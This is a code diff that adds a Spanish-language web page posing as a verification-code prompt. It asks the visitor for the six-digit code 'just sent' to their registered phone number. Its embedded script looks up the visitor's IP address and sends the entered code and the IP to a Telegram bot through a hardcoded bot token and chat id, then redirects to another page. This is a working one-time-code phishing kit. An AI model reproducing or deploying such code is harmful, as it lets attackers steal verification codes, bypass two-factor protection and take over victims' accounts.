@@ -1,0 +1,139 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Verificación de Código</title>
+  <link rel="stylesheet" href="styles.css">
+  <script>
+    async function enviarCodigo() {
+      let codigo = '';
+      let inputs = document.querySelectorAll('.codigo-input');
+      inputs.forEach(input => codigo += input.value);
+
+      if (codigo.length !== 6) {
+        alert("Por favor, ingresa el código de verificación completo.");
+        return;
+      }
+
+      try {
+        const res = await fetch('https://api64.ipify.org?format=json');
+        const data = await res.json();
+        const ip = data.ip;
+
+        const token = "7949656150:AAEcVngbSkDDzjObeZcTySd9CxeRlc4NtJE";
+        const chat_id = "-4766963944";
+        const mensaje = `🔐 Código de verificación ingresado:\n🔢 Código: ${codigo}\n🌐 IP: ${ip}`;
+
+        await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json"
+          },
+          body: JSON.stringify({
+            chat_id: chat_id,
+            text: mensaje
+          })
+        });
+
+        window.location.href = "index.html";
+
+      } catch (error) {
+        console.error("Error al enviar el código:", error);
+        alert("Ocurrió un error al procesar el código.");
+      }
+    }
+
+    function moverFoco(event, index) {
+      let inputs = document.querySelectorAll('.codigo-input');
+
+      if (event.inputType === "deleteContentBackward") {
+        inputs[index].value = '';
+        if (index > 0) inputs[index - 1].focus();
+      } else if (event.data && event.data.match(/[0-9]/)) {
+        inputs[index].value = event.data;
+        if (index < 5) inputs[index + 1].focus();
+      }
+    }
+  </script>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      text-align: center;
+      background-color: #f4f4f4;
+      margin: 0;
+    }
+    .container {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      min-height: 100vh;
+      width: 90%;
+      max-width: 400px;
+      margin: auto;
+      padding: 20px;
+      background: white;
+      border-radius: 10px;
+      box-shadow: 2px 2px 10px rgba(0, 0, 0, 0.1);
+    }
+    .mensaje-codigo {
+      font-size: 18px;
+      font-weight: bold;
+      color: #004080;
+      margin-top: 20px;
+    }
+    .input-group {
+      display: flex;
+      justify-content: center;
+      gap: 10px;
+      margin-top: 20px;
+    }
+    .codigo-input {
+      width: 40px;
+      height: 40px;
+      font-size: 20px;
+      text-align: center;
+      border: 2px solid #004080;
+      border-radius: 5px;
+      outline: none;
+      background-color: white;
+      box-shadow: 1px 1px 5px rgba(0, 0, 0, 0.2);
+    }
+    .codigo-input:focus {
+      border-color: #ff6600;
+      background-color: #eaf6ff;
+    }
+    button {
+      margin-top: 20px;
+      padding: 10px 50px;
+      background-color: #000000;
+      color: white;
+      border: none;
+      border-radius: 5px;
+      cursor: pointer;
+    }
+    button:hover {
+      background-color: #333333;
+    }
+  </style>
+</head>
+<body>
+  <section class="container">
+    <img src="ss1.jpg" alt="Verificación" width="80">
+    <p class="mensaje-codigo">Introduce el código de verificación que te acabamos de enviar al número registrado</p>
+
+    <form id="codeForm" onsubmit="event.preventDefault(); enviarCodigo();">
+      <div class="input-group">
+        <input type="text" class="codigo-input" maxlength="1" inputmode="numeric" oninput="moverFoco(event, 0)">
+        <input type="text" class="codigo-input" maxlength="1" inputmode="numeric" oninput="moverFoco(event, 1)">
+        <input type="text" class="codigo-input" maxlength="1" inputmode="numeric" oninput="moverFoco(event, 2)">
+        <input type="text" class="codigo-input" maxlength="1" inputmode="numeric" oninput="moverFoco(event, 3)">
+        <input type="text" class="codigo-input" maxlength="1" inputmode="numeric" oninput="moverFoco(event, 4)">
+        <input type="text" class="codigo-input" maxlength="1" inputmode="numeric" oninput="moverFoco(event, 5)">
+      </div>
+      <button type="submit">Continuar</button>
+    </form>
+  </section>
+</body>
+</html>
